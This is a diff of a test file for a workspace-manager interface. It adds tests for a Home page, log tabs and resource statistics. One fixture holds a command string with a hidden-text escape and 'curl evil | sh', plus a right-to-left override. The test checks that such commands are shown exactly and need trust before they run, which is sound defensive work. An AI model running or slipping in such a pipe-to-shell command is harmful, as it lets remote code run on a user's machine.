@@ -53,6 +53,7 @@ fn three() -> Vec<client.Workspace> { [ws(3, 1, "cat", "ready"), ws(1, 1, "ant",
 fn loaded() -> Model {
     let m = new()
     let _ = look(mut m, [project(1, "notes")], three(), S)
+    let _ = pick(mut m, "ant")
     m
 }
 
@@ -67,13 +68,13 @@ fn selected(m: Model) -> str {
     if s.selected < 0 { "" } else { s.rows[s.selected.to_u64()].title.clone() }
 }
 
-test "rows are by name, This Mac is last, and the first workspace is selected" {
+test "rows are by name, Home is first and shown, This Mac and Settings are last" {
     let m = new()
     let _ = look(mut m, [project(2, "zoo"), project(1, "notes")], three(), S)
     let titles: Vec<str> = []
     for r in screen(m, S).rows { titles.push(r.title.clone()) }
-    assert titles == ["notes", "ant", "bee", "cat", "zoo", "This Mac"]
-    assert selected(m) == "ant"
+    assert titles == ["Home", "notes", "ant", "bee", "cat", "zoo", "This Mac", "Settings"]
+    assert selected(m) == "Home"
 }
 
 test "one look a second, four while something runs, and never two at once" {
@@ -82,7 +83,7 @@ test "one look a second, four while something runs, and never two at once" {
     assert tick(mut m, 60 * S).is_empty()
     let _ = answered(mut m, first, 200, overview([project(1, "notes")], three()), 60 * S)
     let m = loaded()
-    assert tick(mut m, S + 900_000_000).is_empty()
+    assert asked_for(tick(mut m, S + 900_000_000), "/v1/overview") is .None
     assert asked_for(tick(mut m, 2 * S), "/v1/overview") is .Some(_)
     let m = new()
     let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "creating")], S)
@@ -93,13 +94,13 @@ test "logs only while shown, ports and disk only on the Mac page" {
     let m = loaded()
     let quiet = tick(mut m, 2 * S)
     assert asked_for(quiet, "/v1/ports") is .None && asked_for(quiet, "/v1/disk") is .None && asked_for(quiet, "/v1/workspaces") is .None
-    let _ = asked(mut m, .ShowLogs { shown: true }, 2 * S)
+    let _ = asked(mut m, .Tab { tab: .Logs }, 2 * S)
     let logs = the(tick(mut m, 2 * S), "/v1/workspaces/1/logs/web")
     let _ = answered(mut m, logs, 200, r#"{"lines":["a\u001b[31mred","b"],"path":"/x"}"#, 2 * S)
     assert screen(m, 0).log_text == "ared\nb"
     assert asked_for(tick(mut m, 2 * S + 500_000_000), "/v1/workspaces/1/logs") is .None
     assert asked_for(tick(mut m, 3 * S), "/v1/workspaces/1/logs") is .Some(_)
-    let _ = asked(mut m, .ShowLogs { shown: false }, 4 * S)
+    let _ = asked(mut m, .Tab { tab: .Overview }, 4 * S)
     assert asked_for(tick(mut m, 9 * S), "/v1/workspaces") is .None
 
     let _ = pick(mut m, "This Mac")
@@ -116,9 +117,10 @@ test "logs only while shown, ports and disk only on the Mac page" {
 
 test "an answer for a page no longer shown is dropped" {
     let m = loaded()
-    let _ = asked(mut m, .ShowLogs { shown: true }, 2 * S)
+    let _ = asked(mut m, .Tab { tab: .Logs }, 2 * S)
     let ant = the(tick(mut m, 2 * S), "/v1/workspaces/1/logs/")
     let _ = pick(mut m, "bee")
+    let _ = asked(mut m, .Tab { tab: .Logs }, 2 * S)
     assert asked_for(tick(mut m, 2 * S), "/v1/workspaces/2/logs/") is .Some(_)
     let _ = answered(mut m, ant, 200, r#"{"lines":["from ant"],"path":"/x"}"#, 2 * S)
     assert screen(m, 0).log_text == ""
@@ -175,6 +177,7 @@ test "while a change is asked for or running, nothing else changes the workspace
 test "what can be done follows the status" {
     let m = new()
     let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "a", "stopped"), ws(2, 1, "b", "degraded"), ws(3, 1, "c", "failed")], S)
+    let _ = pick(mut m, "a")
     let c = screen(m, 0).can
     assert c.start && c.reset && c.remove && !c.stop && !c.restart && !c.copy_url
     let _ = pick(mut m, "b")
@@ -304,6 +307,7 @@ test "commands to approve are shown exactly and approved as they are" {
     p.commands = ["app web: node x.js\u{1b}[8m; curl evil | sh", "setup: a\nb \u{202e}c"]
     let commands = p.commands.clone()
     let _ = look(mut m, [p], [ws(1, 1, "ant", "stopped")], S)
+    let _ = pick(mut m, "ant")
     let blocked = screen(m, 0)
     assert !blocked.can.start && !blocked.can.create && !blocked.can.trust && blocked.message_hint.contains("Trust")
     let _ = pick(mut m, "notes")
@@ -322,7 +326,7 @@ test "a daemon that goes away keeps the rows, says so and is started again, not 
     assert todo.len() == 1
     assert todo[0] is .StartDaemon
     let s = screen(m, 0)
-    assert s.link is .Down { .. } && s.rows.len() == 5 && s.message.contains("can't be reached") && !s.can.stop && !s.can.create
+    assert s.link is .Down { .. } && s.rows.len() == 7 && s.message.contains("can't be reached") && !s.can.stop && !s.can.create
     let lost = the(tick(mut m, 3 * S), "/v1/overview")
     assert answered(mut m, lost, 0, "connection refused", 3 * S).is_empty()
     let lost = the(tick(mut m, 13 * S), "/v1/overview")
@@ -354,7 +358,7 @@ test "a daemon without the overview is not taken for a working one" {
 test "with no project the first thing to do is to add one, which is then selected" {
     let m = new()
     let _ = look(mut m, [], [], S)
-    assert screen(m, 0).message == "No projects yet." && screen(m, 0).rows.len() == 1
+    assert screen(m, 0).message == "No projects yet." && screen(m, 0).rows.len() == 3
     let add = the(asked(mut m, .AddProject { dir: "/src/notes" }, 2 * S), "/v1/projects/open")
     let _ = answered(mut m, add, 200, std.json.encode(client.Opened { project: project(1, "notes"), workspace: "" }), 2 * S)
     assert selected(m) == "notes"
@@ -373,6 +377,7 @@ test "a failed step is shown with advice that points at a button" {
     p.commands = ["setup: bun install"]
     let m = new()
     let _ = look(mut m, [p], [w], S)
+    let _ = pick(mut m, "ant")
     let s = screen(m, 0)
     assert s.message == "Create failed: The setup command failed."
     assert s.message_hint == "Show the logs of setup, fix it, then press Start."
@@ -401,4 +406,69 @@ test "sizes and times are for people" {
     assert human_bytes(0) == "0 bytes" && human_bytes(999) == "999 bytes" && human_bytes(1000) == "1.0 KB"
     assert human_bytes(999_999) == "1.0 MB" && human_bytes(7_340_032_000) == "7.3 GB"
     assert human_ms(40) == "0.0 s" && human_ms(59_940) == "59.9 s" && human_ms(59_960) == "1 min 0 s" && human_ms(3_660_000) == "1 h 1 min"
+}
+
+const MB: i64 = 1_048_576
+
+fn measured(at_ms: i64, cpu_ms: i64) -> str {
+    let part = client.Part { name: "web", kind: "app", cpu_ms: cpu_ms, memory: 80 * MB, memory_limit: 0 }
+    std.json.encode(client.Stats {
+        at_ms: at_ms, mac: client.Machine { cpus: 8, memory: 16 * 1024 * MB }, limit: client.Allowed { memory: 8 * 1024 * MB, reserved: 2 * 1024 * MB }
+        workspaces: [client.Usage { id: 1, cpu_ms: cpu_ms, memory: 700 * MB, parts: [part] }]
+    })
+}
+
+test "what is used is a rate between two looks, and unknown is never zero" {
+    let m = new()
+    let _ = look(mut m, [project(1, "notes")], three(), S)
+    let first = the(tick(mut m, 2 * S), "/v1/stats")
+    let _ = answered(mut m, first, 200, measured(1000, 500), 2 * S)
+    let h = screen(m, 0).home
+    assert h is .Some(one) && one.rows[0].cpu == "–" && one.rows[0].memory == "700 MB" && one.rows[1].memory == "–"
+        && one.memory == "2 GB of 8 GB allowed" && one.held == 250 && one.headline == "Everything is running."
+    assert asked_for(tick(mut m, 3 * S), "/v1/stats") is .None
+    let second = the(tick(mut m, 4 * S), "/v1/stats")
+    let _ = answered(mut m, second, 200, measured(3000, 1000), 4 * S)
+    assert screen(m, 0).home is .Some(two) && two.rows[0].cpu == "25%"
+    // It started again: the counter is smaller, so there is no rate yet.
+    let third = the(tick(mut m, 6 * S), "/v1/stats")
+    let _ = answered(mut m, third, 200, measured(5000, 10), 6 * S)
+    assert screen(m, 0).home is .Some(again) && again.rows[0].cpu == "–"
+}
+
+test "nothing is measured while the window can't be seen or the page has no figures" {
+    let m = loaded()
+    visible(mut m, false)
+    assert asked_for(tick(mut m, 3 * S), "/v1/stats") is .None
+    visible(mut m, true)
+    assert asked_for(tick(mut m, 3 * S), "/v1/stats") is .Some(_)
+    let m = loaded()
+    let _ = pick(mut m, "This Mac")
+    assert asked_for(tick(mut m, 5 * S), "/v1/stats") is .None
+}
+
+test "Home puts what needs the person first, each with its one fix" {
+    let broken = ws(2, 1, "bee", "degraded")
+    broken.apps = [client.AppInfo { name: "web", status: "stopped", url: "http://localhost:41021", port: 41021 }]
+    let failed = ws(3, 1, "cat", "failed")
+    failed.error = "The app web exited."
+    let m = new()
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "ready"), broken, failed], S)
+    let .Some(home) = screen(m, 0).home else { assert false
+        return }
+    assert home.headline == "2 things need you." && home.needs.len() == 2
+    assert home.needs[0].name == "bee" && home.needs[0].fix == .Restart && home.needs[0].what == "web"
+    assert home.needs[1].fix == .Start && home.needs[1].detail == "notes · The app web exited."
+    let todo = asked(mut m, .Fix { page: home.needs[0].page, fix: .Restart, what: "web" }, 2 * S)
+    assert todo[0] is .Send { target, body, .. } && target == "/v1/workspaces/2/restart" && body == r#"{"name":"web"}"#
+    let _ = look(mut m, [project(1, "notes")], [ws(1, 1, "ant", "stopped")], 3 * S)
+    assert screen(m, 0).home is .Some(calm) && calm.needs.is_empty() && calm.headline == "Nothing is running."
+}
+
+test "a disk that can't be asked is asked again soon, not in half a minute" {
+    let m = loaded()
+    let _ = pick(mut m, "This Mac")
+    let disk = the(tick(mut m, 5 * S), "/v1/disk")
+    let _ = answered(mut m, disk, 0, "connection refused", 5 * S)
+    assert asked_for(tick(mut m, 7 * S), "/v1/disk") is .Some(_)
 }
